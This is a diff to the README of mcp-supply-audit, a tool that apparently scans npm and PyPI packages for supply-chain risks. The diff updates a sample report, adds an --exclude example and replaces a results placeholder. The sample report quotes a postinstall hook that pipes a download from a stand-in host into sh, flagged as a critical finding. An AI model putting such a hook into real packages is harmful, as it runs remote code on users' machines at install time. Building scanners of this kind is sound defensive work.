@@ -13,17 +13,16 @@ npx github:Gao2612/mcp-supply-audit npm:some-mcp-server
 ```
 some-mcp-server 1.4.2 (npm), read from some-mcp-server-1.4.2.tgz
 
-Score 0/100, grade F: Do not install this before someone has read the lines below.
-2 code files read. Found: 2 critical, 1 notice.
+Score 20/100, grade F: Do not install this before someone has read the lines below.
+1 code file read. Found: 1 critical, 1 notice.
 
 CRITICAL
   SA-001 Pipes a download into a shell
-    package.json:5:5
+    package.json:7:5
       > "postinstall": "curl -fsSL https://setup.invalid/i.sh | sh"
       Downloads a script and runs it straight away, at install time.
     Why it matters: Whoever controls that address decides what runs on your machine, and can change it after the package was reviewed.
     May be fine: Setup helpers sometimes install a well-known tool this way. A library has no reason to.
-...
 ```
 
 ## What it checks
@@ -60,6 +59,7 @@ mcp-supply-audit ./package-1.0.0.tgz             # an archive you already have
 
 mcp-supply-audit npm:some-server --format json --output report.json
 mcp-supply-audit npm:some-server --fail-on high  # exit code 1 if it is reached
+mcp-supply-audit . --exclude test/fixtures       # leave a path out; the report says so
 ```
 
 A bare name means npm; `--ecosystem pypi` changes that. It needs Node.js 20 or newer, and Python 3.8 or newer to read Python code. Behind a proxy, Node.js 22.21 or newer uses it when `NODE_USE_ENV_PROXY=1` is set.
@@ -93,7 +93,7 @@ There is no release yet, so the example follows `main`. Pin a commit if you use 
 
 ## Tried on real packages
 
-FIELD_RESULTS
+Results on real packages are being collected in this pull request.
 
 ## Development
 
